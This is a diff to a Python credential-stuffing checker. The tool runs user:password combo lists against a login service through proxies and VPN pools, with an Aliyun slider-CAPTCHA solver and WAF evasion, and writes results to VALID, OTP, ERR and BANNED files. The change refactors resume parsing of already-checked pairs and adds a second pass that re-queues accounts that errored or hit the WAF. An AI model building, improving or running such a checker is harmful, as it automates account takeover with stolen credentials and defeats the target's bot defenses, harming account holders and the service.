@@ -1676,6 +1676,35 @@ async def send_tg(text: str):
 def _norm_combo_key(u: str, p: str) -> str:
     return f"{u.strip().lower()}:{p}"
 
+def _extract_done_norm_key(line: str, fn: str) -> str:
+    line = line.strip()
+    if not line or line.startswith('#'):
+        return ''
+    if fn == '.done_valid.txt':
+        up = line
+    else:
+        m_ts = re.search(r'\|\d{4}-\d{2}-\d{2}[T ]', line)
+        if m_ts:
+            prefix = line[:m_ts.start()]
+            if fn == FILES['VALID']:
+                m_val = re.search(r'\|[A-Za-z0-9+/=_-]{8,}\|\d+\|', prefix)
+                if m_val:
+                    up = prefix[:m_val.start()].strip()
+                else:
+                    up = prefix.rsplit('|', 3)[0].strip() if prefix.count('|') >= 3 else prefix.split('|', 1)[0].strip()
+            elif fn in (FILES['OTP'], FILES['ERR']):
+                up = prefix.rsplit('|', 1)[0].strip()
+            else:
+                if '|BANNED:' in prefix:
+                    prefix = prefix.rsplit('|BANNED:', 1)[0]
+                up = prefix.strip()
+        else:
+            up = line.split('|', 1)[0].strip()
+    if ':' in up:
+        cu, cp = up.split(':', 1)
+        return _norm_combo_key(cu, cp)
+    return up.lower()
+
 def load_done() -> set[str]:
     """Resume: collect already-processed user:pass pairs from output files."""
     done = set()
@@ -1685,36 +1714,38 @@ def load_done() -> set[str]:
             try:
                 with open(fp, 'r', encoding='utf-8-sig', errors='ignore') as f:
                     for line in f:
-                        line = line.strip()
-                        if line and not line.startswith('#'):
-                            if fn == '.done_valid.txt':
-                                up = line
-                            else:
-                                m_ts = re.search(r'\|\d{4}-\d{2}-\d{2}[T ]', line)
-                                if m_ts:
-                                    prefix = line[:m_ts.start()]
-                                    if fn == FILES['VALID']:
-                                        m_val = re.search(r'\|[A-Za-z0-9+/=_-]{8,}\|\d+\|', prefix)
-                                        if m_val:
-                                            up = prefix[:m_val.start()].strip()
-                                        else:
-                                            up = prefix.rsplit('|', 3)[0].strip() if prefix.count('|') >= 3 else prefix.split('|', 1)[0].strip()
-                                    elif fn == FILES['OTP']:
-                                        up = prefix.rsplit('|', 1)[0].strip()
-                                    else:
-                                        if '|BANNED:' in prefix:
-                                            prefix = prefix.rsplit('|BANNED:', 1)[0]
-                                        up = prefix.strip()
-                                else:
-                                    up = line.split('|', 1)[0].strip()
-                            if ':' in up:
-                                cu, cp = up.split(':', 1)
-                                done.add(_norm_combo_key(cu, cp))
-                            elif up:
-                                done.add(up.lower())
+                        nk = _extract_done_norm_key(line, fn)
+                        if nk:
+                            done.add(nk)
             except Exception:
                 pass
     return done
+
+def _prepare_err_recheck(err_map: dict[str, tuple[str, str]], done_set: set[str], combo_q, acct_retries: dict) -> int:
+    """Re-queue errored/WAF-unsolved accounts once at end of file and prune stale err.txt lines."""
+    retry_items = [(k, pair) for k, pair in err_map.items() if k not in done_set]
+    err_map.clear()
+    acct_retries.clear()
+    if not retry_items:
+        return 0
+    retry_keys = {k for k, _ in retry_items}
+    err_fp = os.path.join(OUTPUT_DIR, FILES['ERR'])
+    if os.path.exists(err_fp):
+        try:
+            with open(err_fp, 'r', encoding='utf-8-sig', errors='ignore') as f:
+                kept = [ln for ln in f if _extract_done_norm_key(ln, FILES['ERR']) not in retry_keys]
+            tmp_fp = f"{err_fp}.tmp.{os.getpid()}"
+            with open(tmp_fp, 'w', encoding='utf-8') as f:
+                f.writelines(kept)
+            os.replace(tmp_fp, err_fp)
+        except OSError as e:
+            dbg(f"_prepare_err_recheck strip err.txt error: {e}")
+    n = len(retry_items)
+    stats['checked'] = max(0, int(stats.get('checked') or 0) - n)
+    stats['error'] = max(0, int(stats.get('error') or 0) - n)
+    for _, pair in retry_items:
+        combo_q.put_nowait(pair)
+    return n
 
 def load_combos(path: str) -> list[tuple[str, str]]:
     out = []
@@ -5117,7 +5148,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                      ensure_browser=None, browser_state=None, acct_retries=None,
                      wave_limit: int = 0, wave_idx: int = 0, vpn_coord=None,
                      valid_lookup_q: asyncio.Queue | None = None,
-                     tabs_per_ctx: int = 0, shared_browser: bool = True):
+                     tabs_per_ctx: int = 0, shared_browser: bool = True,
+                     err_retry_map: dict | None = None):
     """
     1/2/3-tab worker per browser context with Direct Vue Bridge + Aliyun slider solver.
     """
@@ -5991,6 +6023,8 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                         _PERF.mark_check()
                         try:
                             await handle_result('ERR', {'message': err_msg or f'{kind}_exhausted'}, u, pw, {})
+                            if err_retry_map is not None:
+                                err_retry_map[k_id] = (u, pw)
                         except Exception as he:
                             dbg(f"w{wid} handle_result(ERR) err: {he}")
                         combo_q.task_done()
@@ -7714,9 +7748,10 @@ async def async_main():
         queue.clear()
 
         acct_retries = {}
+        err_retry_map: dict[str, tuple[str, str]] = {}
 
         # Worker wrapper: auto-restart if worker crashes before queue empties / 1k wave limit.
-        async def worker_with_restart(wid: int, p_info, wave_limit: int = 0, wave_idx: int = 0):
+        async def worker_with_restart(wid: int, p_info, wave_limit: int = 0, wave_idx: int = 0, pass_err_map=None):
             MAX_CONSECUTIVE_FAILS = 10
             fail_count = 0
             b_idx = wid % max(1, len(browser_slots))
@@ -7735,6 +7770,7 @@ async def async_main():
                         vpn_coord=vpn_coord, valid_lookup_q=valid_lookup_q,
                         tabs_per_ctx=tabs_per_ctx,
                         shared_browser=(len(browser_slots) < spawn_w or tabs_per_ctx > 1),
+                        err_retry_map=pass_err_map,
                     )
                     if combo_q.pending <= 0 or (wave_limit and _checked_plus_pending() >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                         break  # wave finished / all items processed
@@ -7769,6 +7805,7 @@ async def async_main():
         exit_err = None
         try:
             wave_idx = 0
+            err_retry_pass = 0
             while combo_q.pending > 0 and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
                 _PROXY_FAILS.clear()
                 _PROXY_WAF_STREAK.clear()
@@ -7792,9 +7829,10 @@ async def async_main():
                 render_dashboard(force=True)
 
                 tasks = []
+                _pass_err_map = err_retry_map if err_retry_pass == 0 else None
                 for i in range(num_workers):
                     p_info = proxy_assignments[(i + wave_idx) % NUM_CONTEXTS] if PROXY_ENABLED else None
-                    tasks.append(asyncio.create_task(worker_with_restart(i, p_info, wave_limit=wave_limit, wave_idx=wave_idx)))
+                    tasks.append(asyncio.create_task(worker_with_restart(i, p_info, wave_limit=wave_limit, wave_idx=wave_idx, pass_err_map=_pass_err_map)))
 
                 await asyncio.gather(*tasks)
 
@@ -7810,6 +7848,17 @@ async def async_main():
                     aborted_on_errors = True
                     break
                 if combo_q.pending <= 0:
+                    if err_retry_pass < 1 and err_retry_map:
+                        _rc_n = _prepare_err_recheck(err_retry_map, load_done(), combo_q, acct_retries)
+                        if _rc_n > 0:
+                            err_retry_pass += 1
+                            wave_idx += 1
+                            for _sl in browser_slots:
+                                _sl['state']['force_recycle'] = True
+                            _LIVE_LOGS.append(f" {c(CYAN)}*{W}  {c(CYAN)}File done: rechecking {_rc_n} error/WAF account(s)...{W}")
+                            if not _TUI_ACTIVE:
+                                p_out(f"\n{c(CYAN)}[*] File done — rechecking {_rc_n} error/WAF account(s)...{W}")
+                            continue
                     work_finished = True
                     break
                 if stats['checked'] == checked_before or _checked_plus_pending() < wave_limit:
